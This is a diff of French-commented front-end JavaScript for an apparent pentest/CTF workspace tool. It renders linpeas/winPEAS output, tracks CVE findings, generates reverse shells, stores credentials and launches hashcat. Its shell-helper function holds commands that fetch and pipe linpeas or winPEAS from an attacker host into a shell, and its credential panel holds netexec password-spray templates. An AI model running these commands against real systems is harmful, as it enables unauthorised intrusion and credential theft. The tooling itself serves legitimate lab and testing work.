+    else if (n === 1) st.bold = true;
+    else if (n === 2) st.dim = true;
+    else if (n === 3) st.italic = true;
+    else if (n === 4) st.under = true;
+    else if (n === 7) st.inv = true;
+    else if (n === 22) { st.bold = false; st.dim = false; }
+    else if (n === 23) st.italic = false;
+    else if (n === 24) st.under = false;
+    else if (n === 27) st.inv = false;
+    else if (n >= 30 && n <= 37) st.fg = n - 30;
+    else if (n >= 90 && n <= 97) st.fg = n - 90 + 8;
+    else if (n === 39) st.fg = null;
+    else if (n >= 40 && n <= 47) st.bg = n - 40;
+    else if (n >= 100 && n <= 107) st.bg = n - 100 + 8;
+    else if (n === 49) st.bg = null;
+    else if ((n === 38 || n === 48) && p[i + 1] === 5) { st[n === 38 ? "fg" : "bg"] = color256(p[i + 2] & 255); i += 2; }
+    else if ((n === 38 || n === 48) && p[i + 1] === 2) {
+      st[n === 38 ? "fg" : "bg"] = `rgb(${p[i + 2] & 255},${p[i + 3] & 255},${p[i + 4] & 255})`; i += 4;
+    }
+  }
+  return st;
+}
+
+const isPlain = (st) => st.fg == null && st.bg == null && !st.bold && !st.dim && !st.italic && !st.under && !st.inv;
+const isRed = (c) => c === 1 || c === 9;
+const isYellow = (c) => c === 3 || c === 11;
+
+// Une ligne brute -> { plain, segs: [[texte, style]], level } ; level 2 = rouge sur
+// jaune (linpeas « 95 % »), 1 = rouge gras (piste intéressante chez linpeas/winPEAS).
+function parseLine(raw, st) {
+  let line = raw.replace(OTHER_ESC, "");
+  if (line.endsWith("\r")) line = line.slice(0, -1);
+  const cr = line.lastIndexOf("\r");                 // barre de progression : seule la dernière version compte
+  if (cr >= 0) line = line.slice(cr + 1);
+  const segs = []; let last = 0, level = 0, m;
+  SGR_RE.lastIndex = 0;
+  const push = (t) => {
+    if (!t) return;
+    segs.push([t, st]);
+    if (isRed(st.fg) && isYellow(st.bg)) level = 2;
+    else if (isRed(st.fg) && st.bold && level < 1 && t.trim()) level = 1;
+  };
+  while ((m = SGR_RE.exec(line))) { push(line.slice(last, m.index)); st = applySgr(st, m[1]); last = m.index + m[0].length; }
+  push(line.slice(last));
+  return { line: { plain: segs.map((x) => x[0]).join(""), segs, level }, st };
+}
+
+function styleSpan(text, st) {
+  const span = document.createElement("span");
+  let fg = st.fg, bg = st.bg;
+  if (st.inv) [fg, bg] = [bg ?? 0, fg ?? 7];
+  const lightBg = [3, 7, 11, 15].includes(bg);            // fond jaune/blanc : texte foncé pour rester lisible
+  if (fg != null && lightBg && typeof fg === "number") span.style.color = isRed(fg) ? "#a3001a" : "#0a0c20";
+  else if (fg != null) span.style.color = typeof fg === "number" ? PALETTE16[st.bold && fg < 8 ? fg + 8 : fg] : fg;
+  if (bg != null) span.style.backgroundColor = typeof bg === "number" ? PALETTE16[bg] : bg;
+  if (st.bold) span.style.fontWeight = "700";
+  if (st.dim) span.style.opacity = ".65";
+  if (st.italic) span.style.fontStyle = "italic";
+  if (st.under) span.style.textDecoration = "underline";
+  if (/CVE-|EDB-/i.test(text)) span.append(linkify(text)); else span.textContent = text;
+  return span;
+}
+
+// ── Filtre de la console ──────────────────────────────────────────────────────
+// Motifs toujours considérés comme importants, quel que soit l'outil.
+const GENERIC_IMP = [/\b(password|passwd|pwd|secret|token|api[_-]?key|credential)s?\b/i,
+  /CVE-\d{4}-\d+/, /VULNERABLE/, /\[\+\]/, /(flag|HTB|THM|RM)\{/i];
+const C = { lines: [], tail: "", st: BLANK, imp: [], peas: false, pending: false };
+
+function consoleReset(text = "") { C.lines = []; C.tail = ""; C.st = BLANK; C.peas = false; consoleFeed(text); }
+
+function consoleFeed(data) {
+  const parts = (C.tail + data).split("\n");
+  C.tail = parts.pop();
+  for (const raw of parts) {
+    const r = parseLine(raw, C.st); C.st = r.st; C.lines.push(r.line);
+    if (!C.peas && C.lines.length < 400 && /linpeas|winpeas|PEASS-ng/i.test(r.line.plain)) C.peas = true;
+  }
+}
+
+function allLines() {
+  if (!C.tail) return C.lines;
+  return [...C.lines, parseLine(C.tail, C.st).line];       // ligne en cours (prompt d'un shell)
+}
+
+function jobImportant(job) {
+  const tool = job && S.reg.tools.find((t) => t.id === job.tool);
+  const pats = [];
+  for (const p of (tool && tool.highlight) || []) { try { pats.push(new RegExp(p, "i")); } catch {} }
+  return [...pats, ...GENERIC_IMP];
+}
+
+function filterFn() {
+  const q = $("#flt").value;
+  if (!q) return null;
+  const m = q.match(/^\/(.+)\/([a-z]*)$/);
+  if (m) {
+    try { const re = new RegExp(m[1], m[2].includes("i") ? m[2] : m[2] + "i"); $("#flt").classList.remove("bad"); return (l) => re.test(l); }
+    catch { $("#flt").classList.add("bad"); return () => true; }
+  }
+  const low = q.toLowerCase();
+  return (l) => l.toLowerCase().includes(low);
+}
+
+// Niveau d'importance d'une ligne : 2 = linpeas 95 %, 1 = important, 0 = normal
+function importance(l) {
+  if (l.level === 2) return 2;
+  if (l.level === 1 && C.peas) return 1;
+  return C.imp.some((re) => re.test(l.plain)) ? 1 : 0;
+}
+
+function visibleLines() {
+  const lines = allLines();
+  const f = filterFn(), inv = $("#flt-inv").checked, onlyImp = $("#flt-imp").checked;
+  let out = [];
+  for (const l of lines) {
+    const imp = importance(l);
+    if (onlyImp && !imp) continue;
+    if (f && f(l.plain) === inv) continue;
+    out.push([l, imp]);
+  }
+  // Importants sur une sortie linpeas/winPEAS : les « 95 % » d'abord, puis le reste
+  if (onlyImp && C.peas) out = [...out.filter((x) => x[1] === 2), ...out.filter((x) => x[1] !== 2)];
+  return { out, total: lines.length };
+}
+
+function renderConsole() {
+  C.pending = false;
+  const c = $("#console");
+  const stick = c.scrollHeight - c.scrollTop - c.clientHeight < 80;
+  const { out, total } = visibleLines();
+  const shown = out.slice(-5000);              // on garde le navigateur fluide
+  const frag = document.createDocumentFragment();
+  for (const [l, imp] of shown) {
+    const div = document.createElement("div");
+    if (imp) div.className = imp === 2 ? "imp imp2" : "imp";
+    if (!l.segs.length) div.textContent = " ";
+    for (const [t, st] of l.segs) div.append(isPlain(st) && !/CVE-|EDB-/i.test(t) ? t : styleSpan(t, st));
+    frag.append(div);
+  }
+  c.replaceChildren(frag);
+  const filtered = $("#flt").value || $("#flt-imp").checked;
+  const hot = C.peas ? allLines().filter((l) => l.level === 2).length : 0;
+  $("#flt-count").textContent = (filtered ? `${out.length} / ${total} lignes` : `${total} lignes`) +
+    (hot ? ` · ${hot} vecteur(s) 95 %` : "");
+  if (stick) c.scrollTop = c.scrollHeight;
+}
+
+function scheduleConsole() {
+  if (!C.pending) { C.pending = true; requestAnimationFrame(renderConsole); }
+}
+
+// ── Boutons pour les shells reçus (listener, evil-winrm…) ─────────────────────
+const SHELL_TOOLS = new Set(["listener", "evil-winrm"]);
+const SH = { os: localStorage.getItem("chocoshellos") || "linux" };
+
+function sendStdin(data) {
+  if (!S.job) return;
+  sock.send(JSON.stringify({ type: "stdin", job: S.job, data }));
+}
+
+function consoleSize() {
+  const c = $("#console");
+  const probe = h("span", {}, "M".repeat(20)); c.append(probe);
+  const w = probe.getBoundingClientRect().width / 20 || 8, hgt = probe.getBoundingClientRect().height || 18;
+  probe.remove();
+  return { cols: Math.max(80, Math.floor((c.clientWidth - 16) / w)), rows: Math.max(24, Math.floor((c.clientHeight - 16) / hgt)) };
+}
+
+function shellCommands() {
+  const lh = S.state.lhost || S.lhost || "LHOST", port = S.reg.defaults.http_port || "8000";
+  const base = `http://${lh}:${port}`;
+  const { rows, cols } = consoleSize();
+  if (SH.os === "windows") return [
+    ["Qui suis-je", "whoami /all & hostname & ipconfig", "Utilisateur, privilèges (SeImpersonate…), réseau"],
+    ["PowerShell", "powershell -nop -ep bypass", "Passer de cmd à PowerShell"],
+    ["winPEAS", `powershell -c "iwr ${base}/winPEASx64.exe -OutFile $env:TEMP\\wp.exe; & $env:TEMP\\wp.exe"`,
+      `Télécharge winPEAS depuis « Servir linpeas/winpeas » (${base}) et le lance`],
+    ["Ctrl-C", "\x03", "Envoie Ctrl-C au programme en cours"],
+  ];
+  return [
+    ["1. PTY python3", `python3 -c 'import pty; pty.spawn("/bin/bash")'`, "Vrai terminal : su, sudo, ssh deviennent utilisables"],
+    ["PTY script", "script -qc /bin/bash /dev/null", "Si python3 n'est pas sur la cible"],
+    ["2. TERM + taille", `export TERM=xterm-256color SHELL=/bin/bash; stty rows ${rows} cols ${cols}`, "Couleurs, clear, nano/vim à la bonne taille (après le PTY)"],
+    ["Qui suis-je", "id; hostname; uname -a; (ip -br a || ifconfig) 2>/dev/null; sudo -n -l 2>/dev/null", "Utilisateur, groupes, noyau, réseau, sudo sans mot de passe"],
+    ["linpeas", `(curl -s ${base}/linpeas.sh || wget -qO- ${base}/linpeas.sh) | sh`,
+      `Télécharge linpeas depuis « Servir linpeas/winpeas » (${base}) et le lance ; filtre ensuite avec Importants`],
+    ["Ctrl-C", "\x03", "Envoie Ctrl-C (seulement après le PTY, sinon le shell meurt)"],
+  ];
+}
+
+function renderShellTools(job) {
+  const box = $("#shell-tools");
+  const show = !!job && job.status === "running" && SHELL_TOOLS.has(job.tool);
+  box.hidden = !show;
+  if (!show) return;
+  if (job.tool === "evil-winrm") SH.os = "windows";
+  const osBtn = (os, label) => h("button", { type: "button", class: `seg-btn${SH.os === os ? " active ctf" : ""}`,
+    onclick: () => { SH.os = os; localStorage.setItem("chocoshellos", os); renderShellTools(job); } }, label);
+  box.replaceChildren(
+    h("div", { class: "seg" }, osBtn("linux", "Linux"), osBtn("windows", "Windows")),
+    ...shellCommands().map(([label, cmd, why]) => h("button", { type: "button", class: "ghost small", title: `${why}\n\n${cmd === "\x03" ? "Ctrl-C" : cmd}`,
+      onclick: () => { sendStdin(cmd === "\x03" ? "\x03" : cmd + "\n"); $("#stdin").focus(); } }, label)));
+}
+
+async function selectJob(id) {
+  S.job = id; renderJobs();
+  const job = S.jobs.find((j) => j.id === id);
+  $("#console-title").textContent = job ? job.command : id;
+  const running = job && job.status === "running";
+  $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
+  renderShellTools(job);
+  C.imp = jobImportant(job);
+  try { consoleReset(await api(`/api/workspaces/${S.ws}/jobs/${id}/log`)); }
+  catch { consoleReset(); }
+  renderConsole(); scrollConsole(true);
+}
+
+function scrollConsole(force) {
+  const c = $("#console");
+  if (force || c.scrollHeight - c.scrollTop - c.clientHeight < 80) c.scrollTop = c.scrollHeight;
+}
+
+let sock;
+function connect() {
+  sock = new WebSocket(`${location.protocol === "https:" ? "wss" : "ws"}://${location.host}/ws?t=${TOKEN}`);
+  sock.onmessage = async (ev) => {
+    const msg = JSON.parse(ev.data);
+    if (msg.type === "output" && msg.job === T.installJob) {
+      const log = $("#gh-log"); log.append(msg.data.replace(ANSI, "")); log.scrollTop = log.scrollHeight;
+    } else if (msg.type === "job" && msg.job.id === T.installJob && msg.job.status !== "running") {
+      installFinished(msg.job);
+    } else if (msg.type === "output" && msg.job === S.job) {
+      consoleFeed(msg.data); scheduleConsole();
+    } else if (msg.type === "job" && msg.job.workspace === S.ws) {
+      const i = S.jobs.findIndex((j) => j.id === msg.job.id);
+      if (i >= 0) S.jobs[i] = msg.job; else S.jobs.unshift(msg.job);
+      renderJobs();
+      if (msg.job.status !== "running" || i < 0) scheduleDash();
+      if (msg.job.id === S.job) {
+        const running = msg.job.status === "running";
+        $("#stdin-form").hidden = !running; $("#console-stop").hidden = !running;
+        renderShellTools(msg.job);
+      }
+    } else if (msg.type === "playbook" && msg.run.workspace === S.ws) {
+      const wasRunning = !!running();
+      upsertRun(msg.run);
+      if (wasRunning !== !!running()) render();
+      else scheduleDash();
+    } else if (msg.type === "state" && msg.workspace === S.ws) {
+      await refreshState();
+    }
+  };
+  sock.onclose = (ev) => { if (ev.code !== 4401) setTimeout(connect, 1500); };
+}
+
+// ── Blocs spécifiques aux phases ──────────────────────────────────────────────
+const R = { sort: { key: "confidence", dir: 1 }, q: "", source: "", status: new Set(), showAll: false };
+const CONF_ORDER = { "confirmé": 0, "probable": 1, "à vérifier": 2, "écarté": 3 };
+const CONF_CLASS = { "confirmé": "c-ok", "probable": "c-prob", "à vérifier": "c-verify", "écarté": "c-off" };
+
+async function verifyCve(f, all = false) {
+  try {
+    const r = await api(`/api/workspaces/${S.ws}/cves/verify`, { method: "POST",
+      body: all ? { all: true } : { cve: f.cve, host: f.host, port: f.port } });
+    toast(`${r.jobs.length} vérification(s) lancée(s)` + (r.errors.length ? ` · ${r.errors.join(" ; ")}` : ""));
+    await refreshJobs();
+    if (!all && r.jobs[0]) selectJob(r.jobs[0].id);
+  } catch (e) { toast(e.message, true); }
+}
+
+function findingsBlock(sources) {
+  const everything = S.state.findings.filter((f) => sources.includes(f.source));
+  if (!everything.length) return h("div");
+  const hidden = everything.filter((f) => f.confidence === "à vérifier" || f.confidence === "écarté");
+  const all = R.showAll ? everything : everything.filter((f) => !hidden.includes(f));
+  const wrap = h("div", { class: "panel" });
+  const cols = [["source", "Source"], ["confidence", "Confiance"], ["status", "Statut"], ["size", "Taille"],
+    ["title", "Résultat"], ["detail", "Détail"]];
+  const hasStatus = everything.some((f) => f.status != null);
+  const hasCve = everything.some((f) => f.source === "cve");
+  const shownCols = cols.filter(([k]) => (hasStatus || (k !== "status" && k !== "size")) && (hasCve || k !== "confidence"));
+  const srcs = [...new Set(all.map((f) => f.source))];
+  const statuses = [...new Set(all.map((f) => f.status).filter((x) => x != null))].sort();
+
+  const draw = () => {
+    const q = R.q.toLowerCase();
+    let rows = all.filter((f) =>
+      (!R.source || f.source === R.source) &&
+      (!R.status.size || R.status.has(f.status)) &&
+      (!q || `${f.title} ${f.detail} ${f.url}`.toLowerCase().includes(q)));
+    const { key, dir } = R.sort;
+    const val = (f) => key === "confidence" ? (f.confidence ? CONF_ORDER[f.confidence] : null) : f[key];
+    rows.sort((a, b) => {
+      const x = val(a), y = val(b);
+      if (x == null && y == null) return 0;
+      if (x == null) return 1;
+      if (y == null) return -1;
+      return (typeof x === "number" && typeof y === "number" ? x - y : String(x).localeCompare(String(y), "fr", { numeric: true })) * dir;
+    });
+    const head = h("tr", {}, shownCols.map(([k, label]) => h("th", { onclick: () => {
+      R.sort = { key: k, dir: R.sort.key === k ? -R.sort.dir : 1 }; draw(); } },
+      label + (R.sort.key === k ? (R.sort.dir > 0 ? " ▲" : " ▼") : ""))));
+    const body = rows.map((f) => h("tr", {}, shownCols.map(([k]) => {
+      if (k === "source") return h("td", {}, h("span", { class: `badge src-${f.source}` }, f.source));
+      if (k === "status") return h("td", { class: f.status ? `st-${String(f.status)[0]}` : "" }, f.status ?? "");
+      if (k === "confidence") return h("td", {}, f.confidence ? h("span", { class: `conf ${CONF_CLASS[f.confidence]}` }, f.confidence) : "",
+        f.checkable && f.confidence !== "confirmé" ? h("button", { class: "ghost small verify", title: "Lancer la commande de vérification",
+          onclick: () => verifyCve(f) }, "Vérifier") : null);
+      if (k === "title") return h("td", {}, f.url ? h("a", { href: f.url, target: "_blank", rel: "noreferrer" }, f.title) : h("strong", {}, linkify(f.title)));
+      if (k === "detail") return h("td", { class: "detail" }, linkify(f.detail));
+      return h("td", {}, f[k] ?? "");
+    })));
+    table.replaceChildren(head, ...body);
+    count.textContent = rows.length === all.length ? `${all.length}` : `${rows.length} / ${all.length}`;
+  };
+
+  const table = h("table", { class: "sortable" });
+  const count = h("span");
+  const search = h("input", { placeholder: "Filtrer les résultats…", value: R.q });
+  search.oninput = () => { R.q = search.value; draw(); };
+  const srcSel = srcs.length > 1 ? h("select", { onchange: (e) => { R.source = e.target.value; draw(); } },
+    h("option", { value: "" }, "Toutes les sources"), srcs.map((x) => h("option", { value: x, selected: R.source === x }, x))) : null;
+  const chips = statuses.map((st) => {
+    const c = h("button", { class: "chip" + (R.status.has(st) ? " on" : ""), onclick: () => {
+      R.status.has(st) ? R.status.delete(st) : R.status.add(st); c.classList.toggle("on"); draw(); } }, String(st));
+    return c;
+  });
+  const toggle = hidden.length ? h("label", { class: "chk small" },
+    h("input", { type: "checkbox", checked: R.showAll, onchange: (e) => { R.showAll = e.target.checked; render(); } }),
+    `Afficher « à vérifier » et « écarté » (${hidden.length})`) : null;
+  const checkable = everything.filter((f) => f.checkable && (f.confidence === "probable" || f.confidence === "à vérifier"));
+  const verifyAll = checkable.length ? h("button", { class: "small", onclick: () => verifyCve(null, true) },
+    `Vérifier les CVE (${checkable.length})`) : null;
+  wrap.append(h("h3", {}, "Résultats (", count, ")"),
+    h("div", { class: "res-tools" }, search, srcSel, chips.length ? h("span", { class: "muted small" }, "Statut :") : null, chips, toggle, verifyAll),
+    h("div", { class: "res-wrap" }, table));
+  draw();
+  return wrap;
+}
+
+function revshellBlock() {
+  const lhost = h("input", { value: S.state.lhost || S.lhost, placeholder: "IP tun0" });
+  const lport = h("input", { value: S.reg.defaults.lport || "4444", size: 6 });
+  const list = h("div");
+  const gen = async () => {
+    if (!lhost.value.trim()) { list.replaceChildren(h("p", { class: "muted" }, "Indique ton IP (tun0 sur HTB) pour générer les shells.")); return; }
+    try {
+      const shells = await api(`/api/revshells?lhost=${encodeURIComponent(lhost.value)}&lport=${encodeURIComponent(lport.value)}`);
+      list.replaceChildren(...shells.map((s) => h("div", { class: "shell" },
+        h("div", { class: "card-head" }, h("strong", {}, s.name), h("span", { class: "badge" }, s.os),
+          h("button", { class: "small ghost", onclick: () => copy(s.cmd) }, "Copier")),
+        h("pre", { class: "preview" }, s.cmd))));
+      api(`/api/workspaces/${S.ws}`, { method: "PATCH", body: { lhost: lhost.value } });
+    } catch (e) { list.replaceChildren(h("p", { class: "error" }, e.message)); }
+  };
+  lhost.oninput = lport.oninput = () => { clearTimeout(gen._t); gen._t = setTimeout(gen, 300); };
+  gen();
+  return h("div", { class: "panel" }, h("h3", {}, "Reverse shells"),
+    h("div", { class: "row left" }, h("label", {}, "LHOST", lhost), h("label", {}, "LPORT", lport)), list);
+}
+
+function workspaceBlock() {
+  const st = S.state;
+  const notes = h("textarea", { rows: 10, placeholder: "Notes libres : pistes, flags… (les identifiants ont leur onglet)" });
+  notes.value = st.notes;
+  notes.oninput = () => { clearTimeout(notes._t); notes._t = setTimeout(() =>
+    api(`/api/workspaces/${S.ws}`, { method: "PATCH", body: { notes: notes.value } }).then(() => toast("Notes enregistrées")), 800); };
+
+  const domain = h("input", { value: st.domain, placeholder: "box.htb" });
+  const scope = h("input", { value: st.scope.join(", ") });
+  const save = async () => {
+    try {
+      await api(`/api/workspaces/${S.ws}`, { method: "PATCH", body: {
+        domain: domain.value.trim(), scope: scope.value.split(",").map((s) => s.trim()).filter(Boolean) } });
+      toast("Workspace mis à jour"); await refreshState();
+    } catch (e) { toast(e.message, true); }
+  };
+  const exportMd = async () => {
+    const md = await api(`/api/workspaces/${S.ws}/report.md`);
+    const a = h("a", { href: URL.createObjectURL(new Blob([md], { type: "text/markdown" })), download: `${S.ws}.md` });
+    a.click();
+  };
+
+  return h("div", {},
+    h("div", { class: "panel" }, h("h3", {}, "Cible"),
+      h("div", { class: "row left" }, h("label", {}, "Domaine", domain), h("label", { class: "grow" }, "Scope", scope),
+        h("button", { onclick: save }, "Enregistrer"))),
+    h("div", { class: "panel" }, h("h3", {}, `Services (${st.services.length})`),
+      st.services.length ? h("table", {}, h("tr", {}, ["Hôte", "Port", "Service", "Version"].map((c) => h("th", {}, c))),
+        st.services.map((s) => h("tr", {}, h("td", {}, s.host), h("td", {}, `${s.port}/${s.protocol}`),
+          h("td", {}, s.name), h("td", {}, `${s.product} ${s.version}`))))
+        : h("p", { class: "muted" }, "Lance un scan Nmap pour remplir cette liste.")),
+    st.urls.length ? h("div", { class: "panel" }, h("h3", {}, "URLs"),
+      h("ul", {}, st.urls.map((u) => h("li", {}, h("a", { href: u, target: "_blank", rel: "noreferrer" }, u))))) : null,
+    findingsBlock([...new Set(st.findings.map((f) => f.source))]),
+    h("div", { class: "panel" }, h("h3", {}, "Notes"), notes),
+    h("div", { class: "row left" }, h("button", { onclick: exportMd }, "Exporter l'état en Markdown"),
+      h("span", { class: "muted small" }, "Pour un writeup HTB ou une trame de rapport de pentest : onglet « Journal & writeup ».")));
+}
+
+// ── Identifiants ──────────────────────────────────────────────────────────────
+const KINDS = ["mot de passe", "hash NTLM", "hash AS-REP", "hash Kerberoast", "hash NetNTLMv2", "hash", "clé SSH", "token", "autre"];
+
+async function crackCred(c, all = false) {
+  try {
+    const r = await api(`/api/workspaces/${S.ws}/creds/${c.id}/hashfile`, { method: "POST", body: { all } });
+    const tool = S.reg.tools.find((t) => t.id === "hashcat");
+    if (!tool) return toast("Outil hashcat introuvable", true);
+    toast(`${r.label} : hashcat -m ${r.mode}${r.count > 1 ? ` (${r.count} hashes)` : ""}`);
+    if (!tool.installed) toast("hashcat n'est pas installé : la commande reste copiable", true);
+    runDialog(tool, { hash_mode: r.mode, hashfile: r.path });
+  } catch (e) { toast(e.message, true); }
+}
+const VALID_LABEL = (v) => (v === true ? "valide" : v === false ? "invalide" : "pas testé");
+const CR = { edit: null, show: new Set() };
+
+async function saveCred(body) {
+  try { await api(`/api/workspaces/${S.ws}/creds`, { method: "POST", body }); CR.edit = null; await refreshState(); }
+  catch (e) { toast(e.message, true); }
+}
+
+async function download(path, filename) {
+  try {
+    const txt = await api(path);
+    h("a", { href: URL.createObjectURL(new Blob([txt], { type: "text/plain" })), download: filename }).click();
+  } catch (e) { toast(e.message, true); }
+}
+
+function credForm(c = {}) {
+  const f = {
+    user: h("input", { value: c.user || "", placeholder: "admin, CORP\\jdoe", autocomplete: "off" }),
+    secret: h("input", { value: c.secret || "", placeholder: "mot de passe, hash, clé…", autocomplete: "off", spellcheck: "false" }),
+    kind: h("select", {}, KINDS.map((k) => h("option", { value: k, selected: k === (c.kind || "mot de passe") }, k))),
+    service: h("input", { value: c.service || "", placeholder: "ssh, smb, web…" }),
+    source: h("input", { value: c.source || "", placeholder: "config.php, kerberoast…" }),
+  };
+  const submit = (e) => {
+    e.preventDefault();
+    saveCred({ id: c.id || "", user: f.user.value.trim(), secret: f.secret.value, kind: f.kind.value,
+      service: f.service.value.trim(), source: f.source.value.trim(), valid: c.valid ?? null, note: c.note || "" });
+  };
+  return h("form", { class: "cred-form", onsubmit: submit },
+    h("label", {}, "Utilisateur", f.user), h("label", { class: "grow" }, "Secret", f.secret),
+    h("label", {}, "Type", f.kind), h("label", {}, "Service", f.service), h("label", {}, "Trouvé dans", f.source),
+    h("button", { type: "submit" }, c.id ? "Enregistrer" : "Ajouter"),
+    c.id ? h("button", { type: "button", class: "ghost", onclick: () => { CR.edit = null; render(); } }, "Annuler") : null);
+}
+
+function credsBlock() {
+  const creds = S.state.creds;
+  const setValid = (c, v) => saveCred({ ...c, valid: v });
+  const del = async (c) => {
+    if (!confirmInline(c)) return;
+    await api(`/api/workspaces/${S.ws}/creds/${c.id}`, { method: "DELETE" }); await refreshState();
+  };
+  const masked = (c) => (CR.show.has(c.id) || c.kind === "autre" ? c.secret : "•".repeat(8));
+  const rows = creds.map((c) => CR.edit === c.id
+    ? h("tr", {}, h("td", { colspan: 7 }, credForm(c)))
+    : h("tr", { class: c.valid === false ? "cred-bad" : "" },
+        h("td", {}, h("code", {}, c.user || "—"), c.user ? h("button", { class: "ghost small", title: "Copier l'utilisateur", onclick: () => copy(c.user) }, "⧉") : null),
+        h("td", { class: "secret" }, h("code", { onclick: () => { CR.show.has(c.id) ? CR.show.delete(c.id) : CR.show.add(c.id); render(); }, title: "Afficher / masquer" }, masked(c) || "—"),
+          c.secret ? h("button", { class: "ghost small", title: "Copier le secret", onclick: () => copy(c.secret) }, "⧉") : null),
+        h("td", {}, h("span", { class: "badge" }, c.kind)),
+        h("td", {}, c.service), h("td", { class: "muted small" }, c.source,
+          c.note ? h("div", { class: c.note.includes("cassé") ? "cracked" : "" }, c.note) : null),
+        h("td", {}, h("select", { class: `valid v-${String(c.valid)}`, onchange: (e) => setValid(c, { "true": true, "false": false }[e.target.value] ?? null) },
+          [[null, "pas testé"], [true, "valide"], [false, "invalide"]].map(([v, l]) => h("option", { value: String(v), selected: v === c.valid }, l)))),
+        h("td", { class: "nowrap" },
+          c.kind.includes("hash") ? h("button", { class: "small crack", title: "Casser avec hashcat (mode détecté)", onclick: () => crackCred(c) }, "Casser") : null,
+          h("button", { class: "ghost small", title: "Copier utilisateur:secret", onclick: () => copy(`${c.user}:${c.secret}`) }, "u:s"),
+          h("button", { class: "ghost small", title: "Modifier", onclick: () => { CR.edit = c.id; render(); } }, "✎"),
+          h("button", { class: "ghost small danger-text", title: "Supprimer (2 clics)", onclick: () => del(c) }, "✕"))));
+
+  const hashes = creds.some((c) => c.kind.includes("hash"));
+  const exportBar = h("div", { class: "row left" },
+    h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/users.txt`, "users.txt") }, "users.txt"),
+    h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/passwords.txt`, "passwords.txt") }, "passwords.txt"),
+    hashes ? h("button", { class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/hashes.txt`, "hashes.txt") }, "hashes.txt") : null,
+    ...[...new Set(creds.filter((c) => c.kind.includes("hash") && !c.note.includes("cassé")).map((c) => c.kind))]
+      .filter((k) => creds.filter((c) => c.kind === k).length > 1)
+      .map((k) => h("button", { class: "small crack", onclick: () => crackCred(creds.find((c) => c.kind === k), true) }, `Casser tous les ${k}`)),
+    h("span", { class: "muted small" }, "Les deux premiers sont alignés ligne à ligne (mots de passe pas marqués invalides)."));
+
+  const t = S.state.target;
+  const tips = [
+    `nxc smb ${t} -u users.txt -p passwords.txt --no-bruteforce --continue-on-success`,
+    `nxc ssh ${t} -u users.txt -p passwords.txt --no-bruteforce --continue-on-success`,
+    `nxc winrm ${t} -u users.txt -p passwords.txt --no-bruteforce`,
+    `nxc smb ${t} -u users.txt -p passwords.txt --continue-on-success   # spray croisé`,
+  ];
+  if (S.state.user_count) tips.push(`nxc smb ${t} -u ${S.state.users_file} -p 'MOT_DE_PASSE' --continue-on-success   # spray sur les ${S.state.user_count} utilisateurs trouvés`);
+  return h("div", {},
+    h("div", { class: "panel" }, h("h3", {}, "Ajouter un identifiant"), credForm()),
+    usersPanel(),
+    h("div", { class: "panel" }, h("h3", {}, `Identifiants (${creds.length})`),
+      creds.length ? h("div", { class: "res-wrap" }, h("table", { class: "creds" },
+        h("tr", {}, ["Utilisateur", "Secret", "Type", "Service", "Trouvé dans", "État", ""].map((x) => h("th", {}, x))), rows))
+        : h("p", { class: "muted" }, "Rien pour l'instant. Note ici chaque identifiant trouvé (fichier de config, dump, crack…) : ils seront proposés dans les outils qui demandent un utilisateur et un mot de passe."),
+      creds.length ? exportBar : null),
+    creds.length ? h("div", { class: "panel" }, h("h3", {}, "Tester la réutilisation"),
+      h("ul", { class: "cmds" }, tips.map((c) => h("li", {}, h("code", {}, c), h("button", { class: "ghost small", onclick: () => copy(c.split("   #")[0]) }, "Copier"))))) : null);
+}
+
+// ── Utilisateurs trouvés (kerbrute, rpcclient, nxc, enum4linux…) ─────────────
+const SUSPICIOUS = /pass|pwd|mdp|mot de passe|temp|initial|default|\bpw\b/i;
+
+function usersPanel() {
+  const users = S.state.users;
+  const add = h("input", { placeholder: "Ajouter : jdoe, asmith…", autocomplete: "off" });
+  const submit = async (e) => {
+    e.preventDefault();
+    const names = add.value.split(/[\s,;]+/).filter(Boolean);
+    if (!names.length) return;
+    try { const r = await api(`/api/workspaces/${S.ws}/users`, { method: "POST", body: { names } }); toast(`${r.added} utilisateur(s) ajouté(s)`); await refreshState(); }
+    catch (err) { toast(err.message, true); }
+  };
+  const del = async (u) => { await api(`/api/workspaces/${S.ws}/users/${encodeURIComponent(u.name)}`, { method: "DELETE" }); await refreshState(); };
+  const sus = users.filter((u) => u.desc && SUSPICIOUS.test(u.desc));
+  return h("div", { class: "panel" },
+    h("h3", {}, `Utilisateurs trouvés (${users.length})`),
+    sus.length ? h("p", { class: "hint warn-hint" }, `⚠ ${sus.length} description(s) qui parlent de mot de passe : `,
+      ...sus.slice(0, 3).map((u) => h("span", {}, h("b", {}, u.name), ` « ${u.desc} » `))) : null,
+    users.length ? h("div", { class: "chips" }, users.map((u) => h("span", {
+        class: "chip" + (u.desc && SUSPICIOUS.test(u.desc) ? " sus" : ""), title: `${u.source}${u.desc ? " · " + u.desc : ""}` },
+        u.name, u.desc ? h("span", { class: "muted small" }, " ✎") : null,
+        h("button", { class: "chip-x", title: "Retirer", onclick: () => del(u) }, "×"))))
+      : h("p", { class: "muted" }, "Remplie automatiquement par kerbrute, rpcclient, nxc --users / --rid-brute, enum4linux-ng et l'AS-REP roasting. Utilisée par défaut comme liste d'utilisateurs (AS-REP roasting, sprays…)."),
+    h("form", { class: "row left", onsubmit: submit }, add, h("button", { type: "submit", class: "small" }, "Ajouter"),
+      S.state.user_count ? h("button", { type: "button", class: "ghost small", onclick: () => download(`/api/workspaces/${S.ws}/creds/userlist.txt`, "users.txt") }, `users.txt (${S.state.user_count})`) : null,
+      S.state.user_count ? h("button", { type: "button", class: "ghost small", title: S.state.users_file, onclick: () => copy(S.state.users_file) }, "Copier le chemin") : null));
+}
+
+function confirmInline(c) {
+  // Double-clic de sécurité sans boîte de dialogue : 1er clic arme, 2e (dans les 3 s) supprime.
+  if (confirmInline.armed === c.id) { confirmInline.armed = null; return true; }
+  confirmInline.armed = c.id; toast(`Clique encore sur ✕ pour effacer ${c.user || "cet identifiant"}`);
+  setTimeout(() => { if (confirmInline.armed === c.id) confirmInline.armed = null; }, 3000);
+  return false;
+}
+
+// ── Journal de bord & writeup ─────────────────────────────────────────────────
+const J_KINDS = {
+  start: ["🚩", "Début"], job: ["▶", "Commande"], port: ["🔌", "Ports"], cred: ["🔑", "Identifiant"],
